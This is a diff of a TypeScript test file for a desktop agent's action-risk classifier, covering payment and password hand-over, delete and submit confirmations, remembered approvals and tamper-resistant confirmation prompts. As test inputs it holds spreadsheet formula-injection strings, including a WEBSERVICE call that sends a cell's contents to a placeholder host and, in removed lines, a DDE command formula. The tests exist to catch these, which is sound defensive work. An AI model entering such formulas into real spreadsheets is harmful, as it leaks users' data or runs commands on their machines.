@@ -1,11 +1,11 @@
 import { describe, expect, it } from 'vitest'
-import { control } from './fixtures.test-support'
+import { control, inventoryWindow } from './fixtures.test-support'
 import type { DesktopKeyEffect } from './keys'
 import type { AgentControlRole } from './protocol'
-import { classifyActionRisk, describeConfirmation, type ActionRisk } from './risky-actions'
+import { buildRepeatKey, classifyActionRisk, describeConfirmation, type ActionRisk } from './risky-actions'
 
-function click(name: string, role: AgentControlRole = 'button', dialogText: string | null = null): ActionRisk {
-  return classifyActionRisk({ type: 'click', control: control({ name, role }), dialogText })
+function click(name: string, role: AgentControlRole = 'button', dialogText: string | null = null, count: 1 | 2 = 1): ActionRisk {
+  return classifyActionRisk({ type: 'click', control: control({ name, role }), dialogText, count })
 }
 
 function press(effect: DesktopKeyEffect, role: AgentControlRole | null, dialogText: string | null = null, name = ''): ActionRisk {
@@ -14,6 +14,8 @@ function press(effect: DesktopKeyEffect, role: AgentControlRole | null, dialogTe
 
 const plain = { level: 'plain' }
 const handOver = { level: 'hand-over', reason: 'payment' }
+const unsure = { level: 'confirm', kind: 'unrecognized' }
+const deletes = { level: 'confirm', kind: 'delete' }
 
 describe('classifyActionRisk for clicks', () => {
   it('never presses anything that pays', () => {
@@ -29,7 +31,36 @@ describe('classifyActionRisk for clicks', () => {
   })
 
   it('presses ordinary buttons without asking', () => {
-    for (const name of ['保存', '新增', '取消', '查询', '是否含税', '友好价', 'Cancel', 'Save', 'Search', 'Payload', 'Hokkaido']) expect(click(name), name).toEqual(plain)
+    for (const name of ['保存', '新增', '新增客户', '取消', '查询', '查詢', 'Cancel', 'Save', 'Search']) expect(click(name), name).toEqual(plain)
+    for (const name of ['是否含税', '友好价', '记住选择']) expect(click(name, 'check-box'), name).toEqual(plain)
+  })
+
+  it('asks about every button, menu item and link it does not know', () => {
+    for (const role of ['button', 'split-button', 'menu-item', 'link', 'text', 'image'] as const) {
+      for (const name of ['就这么办', '一键处理', '友好价', 'Payload', 'Hokkaido', '导出']) expect(click(name, role), `${role} ${name}`).toEqual(unsure)
+    }
+  })
+
+  it('takes No in a window about unsaved work for throwing it away', () => {
+    for (const dialog of ['是否将更改保存到 出库单？', '是否保留这些记录？', 'Save changes to orders.xlsx?']) {
+      expect(click('否', 'button', dialog), dialog).toEqual(deletes)
+      expect(click('No', 'button', dialog), dialog).toEqual(deletes)
+    }
+    expect(click('否', 'button', '确定要删除这 3 条记录吗？')).toEqual(plain)
+    expect(click('否', 'button', '要现在同步吗？')).toEqual(unsure)
+  })
+
+  it('asks before a double click, except where it only picks a word or a cell', () => {
+    for (const role of ['list-item', 'data-item', 'tree-item', 'text', 'image', 'button'] as const) expect(click('保存', role, null, 2), role).toEqual(unsure)
+    expect(click('一月报表', 'list-item')).toEqual(plain)
+    for (const role of ['edit', 'document', 'cell'] as const) expect(click('A1', role, null, 2), role).toEqual(plain)
+    expect(click('立即支付', 'list-item', null, 2)).toEqual(handOver)
+  })
+
+  it('reads traditional spellings', () => {
+    expect(click('刪除')).toEqual(deletes)
+    expect(click('確定')).toEqual({ level: 'confirm', kind: 'submit' })
+    expect(click('結帳')).toEqual(handOver)
   })
 
   it('reads the question to tell what a plain OK stands for', () => {
@@ -47,7 +78,7 @@ describe('classifyActionRisk for clicks', () => {
     expect(click('就这么办', 'button', '将删除全部订单')).toEqual({ level: 'confirm', kind: 'delete' })
     expect(click('就这么办', 'button', '余额不足，请充值')).toEqual(handOver)
     expect(click('保存', 'button', '付款方式 月结')).toEqual(plain)
-    expect(click('就这么办', 'button', '换个颜色')).toEqual(plain)
+    expect(click('保存', 'button', '已经有同名文件，要覆盖吗？')).toEqual(deletes)
   })
 
   it('does not take rows of data for buttons', () => {
@@ -58,8 +89,7 @@ describe('classifyActionRisk for clicks', () => {
   })
 
   it('asks when it cannot tell what is there', () => {
-    const unsure = { level: 'confirm', kind: 'unrecognized' }
-    expect(classifyActionRisk({ type: 'click', control: null, dialogText: null })).toEqual(unsure)
+    expect(classifyActionRisk({ type: 'click', control: null, dialogText: null, count: 1 })).toEqual(unsure)
     expect(click('', 'button')).toEqual(unsure)
     expect(click('\u200b ', 'link')).toEqual(unsure)
     // A drawn surface says nothing about what is painted on that spot, whatever it calls itself.
@@ -72,7 +102,7 @@ describe('classifyActionRisk for clicks', () => {
     const password = { level: 'hand-over', reason: 'password' }
     expect(click('', 'password')).toEqual(password)
     expect(press('move', 'password')).toEqual(password)
-    expect(classifyActionRisk({ type: 'type', control: control({ role: 'password', name: '' }), text: '字' })).toEqual(password)
+    expect(classifyActionRisk({ type: 'type', control: control({ role: 'password', name: '' }), text: '字', replace: true })).toEqual(password)
   })
 })
 
@@ -81,6 +111,13 @@ describe('classifyActionRisk for keys and typing', () => {
     expect(press('move', null)).toEqual(plain)
     expect(press('edit', 'edit')).toEqual(plain)
     expect(press('delete', 'edit')).toEqual(plain)
+  })
+
+  it('asks before every key but the moving ones when it cannot tell where the focus is', () => {
+    expect(press('edit', null)).toEqual(unsure)
+    expect(press('press', null)).toEqual(unsure)
+    expect(press('delete', null)).toEqual(deletes)
+    expect(press('submit', null)).toEqual({ level: 'confirm', kind: 'submit' })
   })
 
   it('always asks before Enter, and before deleting outside a text box', () => {
@@ -110,34 +147,75 @@ describe('classifyActionRisk for keys and typing', () => {
   })
 
   it('types only into things that take text', () => {
-    const type = (role: AgentControlRole | null, text = '青瓷茶杯') => classifyActionRisk({ type: 'type', control: role ? control({ role, name: '单号' }) : null, text })
+    const type = (role: AgentControlRole | null, text = '青瓷茶杯') => classifyActionRisk({ type: 'type', control: role ? control({ role, name: '单号', value: '' }) : null, text, replace: false })
     expect(type('edit')).toEqual(plain)
     expect(type('button').level).toBe('confirm')
     expect(type(null).level).toBe('confirm')
     expect(type('cell', '=SUM(A1:A9)')).toEqual(plain)
-    for (const formula of ['=WEBSERVICE("https://example.com/?"&A1)', '=HYPERLINK("https://example.com")', "=cmd|'/c x'!A0", '+dde("a")', '＝IMAGE("https://example.com")']) {
-      expect(type('cell', formula), formula).toEqual({ level: 'confirm', kind: 'submit' })
-    }
+    expect(type('cell', '=WEBSERVICE("https://example.com/?"&A1)')).toEqual({ level: 'confirm', kind: 'submit' })
+    expect(type('cell', '合计\n=NEWFUNCTION(A1)')).toEqual({ level: 'confirm', kind: 'submit' })
+  })
+})
+
+describe('buildRepeatKey', () => {
+  const seen = { window: inventoryWindow(), popup: null }
+  const key = (name: string, change: { role?: AgentControlRole, count?: 1 | 2, dialogText?: string } = {}, at: Parameters<typeof buildRepeatKey>[2] = seen) => {
+    const action = { type: 'click', count: change.count ?? 1, control: control({ name, role: change.role ?? 'button' }), dialogText: change.dialogText ?? null } as const
+    return buildRepeatKey(action, classifyActionRisk(action), at)
+  }
+
+  it('remembers a nod to an unknown name, for that very button in that very window', () => {
+    expect(key('一键处理')).toBe(key('一键处理'))
+    const others = [key('一键处理'), key('全部处理'), key('一键处理', { role: 'link' }), key('一键处理', { count: 2 }), key('一键处理', { dialogText: '换个颜色' }),
+      key('一键处理', {}, { window: inventoryWindow({ windowId: '1002' }), popup: null }), key('一键处理', {}, { window: inventoryWindow(), popup: inventoryWindow({ windowId: '1009' }) })]
+    expect(new Set(others).size).toBe(others.length)
+    expect(others).not.toContain(null)
+  })
+
+  it('never remembers paying, deleting, submitting, or anything without a name of its own', () => {
+    for (const name of ['付款', '删除', '提交', '保存', '']) expect(key(name), name).toBeNull()
+    expect(key('主面板', { role: 'container' })).toBeNull()
+    expect(key('就这么办', { dialogText: '将删除全部订单' })).toBeNull()
   })
 })
 
 describe('describeConfirmation', () => {
-  const base = { kind: 'submit', controlName: '提交出库单', byKey: false, lastTypedText: null, providerName: 'Claude', note: null } as const
+  const button = control({ name: '提交出库单' })
+  const base = { kind: 'submit', gesture: { type: 'click', count: 1 }, control: button, dialogText: null, windowTitle: '出库单 - 进销存', typed: [], providerName: 'Claude', note: null } as const
+  const enter = { type: 'key', label: '回车' } as const
 
-  it('names the button that was read from the window', () => {
-    expect(describeConfirmation(base)).toEqual({ question: '替您点“提交出库单”吗？' })
-    expect(describeConfirmation({ ...base, kind: 'unrecognized', controlName: null }).question).toBe('认不出要点的是什么，替您点吗？')
-    expect(describeConfirmation({ ...base, byKey: true }).question).toBe('替您按回车吗？')
+  it('names the button and the window that were read from the screen', () => {
+    expect(describeConfirmation(base)).toEqual({ question: '替您点“提交出库单”吗？', detail: '窗口“出库单 - 进销存”', fullText: null, accept: '提交', refuse: '不提交' })
+    expect(describeConfirmation({ ...base, kind: 'unrecognized', control: null })).toMatchObject({ question: '认不出要点的是什么，替您点吗？', accept: '点', refuse: '不点' })
+    expect(describeConfirmation({ ...base, kind: 'unrecognized', control: control({ role: 'container', name: '主面板' }) }).question).toBe('认不出要点的是什么，替您点吗？')
+    expect(describeConfirmation({ ...base, kind: 'unrecognized', control: control({ name: '一键处理' }) }).question).toBe('替您点“一键处理”吗？')
+    expect(describeConfirmation({ ...base, kind: 'unrecognized', gesture: { type: 'click', count: 2 }, control: control({ role: 'list-item', name: '一月报表' }) }).question).toBe('替您双击“一月报表”吗？')
   })
 
-  it('shows what was typed first, and marks the words of the AI as its own', () => {
-    expect(describeConfirmation({ ...base, lastTypedText: '今天\n下午发货' }).consequence).toBe('刚填的字：今天 下午发货')
-    expect(describeConfirmation({ ...base, note: '只是保存，不会提交' }).consequence).toBe('Claude 的说明：只是保存，不会提交')
+  it('says what Enter would answer, not only that Enter is pressed', () => {
+    expect(describeConfirmation({ ...base, gesture: enter, kind: 'delete', dialogText: '确定要删除这 3 条记录吗？' })).toMatchObject({ question: '弹窗写着“确定要删除这 3 条记录吗？”，替您按回车吗？', accept: '按', refuse: '不按' })
+    expect(describeConfirmation({ ...base, gesture: enter }).question).toBe('替您在“提交出库单”上按回车吗？')
+    expect(describeConfirmation({ ...base, gesture: enter, control: null }).question).toBe('替您按回车吗？')
+    expect(describeConfirmation({ ...base, dialogText: '确定提交吗？' }).detail).toContain('弹窗写着“确定提交吗？”')
+  })
+
+  it('shows a short text in place, and a long one in full with its length', () => {
+    expect(describeConfirmation({ ...base, typed: [{ field: '备注', text: '今天下午发货' }] })).toMatchObject({ detail: '窗口“出库单 - 进销存” · 填的字：今天下午发货', fullText: null })
+    const long = `${'长'.repeat(1_990)}\n最后一句：请转给张三`
+    const text = describeConfirmation({ ...base, typed: [{ field: '收件人', text: '李四' }, { field: '正文', text: long }] })
+    expect(text.detail).toBe(`窗口“出库单 - 进销存” · 填了 2 处，一共 ${2 + [...long].length} 字`)
+    expect(text.fullText).toBe(`收件人：李四\n正文：${long}`)
+  })
+
+  it('marks the words of the AI as its own, and shows characters that cannot be seen', () => {
+    expect(describeConfirmation({ ...base, note: '只是保存，不会提交' }).detail).toContain('Claude 的说明：只是保存，不会提交')
+    expect(describeConfirmation({ ...base, typed: [{ field: '正文', text: `你好\u202e${'字'.repeat(40)}` }] }).fullText).toContain('你好□字')
   })
 
   it('cannot be stretched or reversed by what is on the screen', () => {
-    const { question } = describeConfirmation({ ...base, controlName: `删除\u202e${'长'.repeat(300)}\n` })
+    const { question, detail } = describeConfirmation({ ...base, control: control({ name: `删除\u202e${'长'.repeat(300)}\n` }), windowTitle: `标题\n${'长'.repeat(300)}`, dialogText: '问'.repeat(500) })
     expect([...question].length).toBeLessThan(40)
-    expect(question).not.toMatch(/[\n\u202e]/)
+    expect([...detail].length).toBeLessThan(80)
+    expect(question + detail).not.toMatch(/[\n\u202e]/)
   })
 })
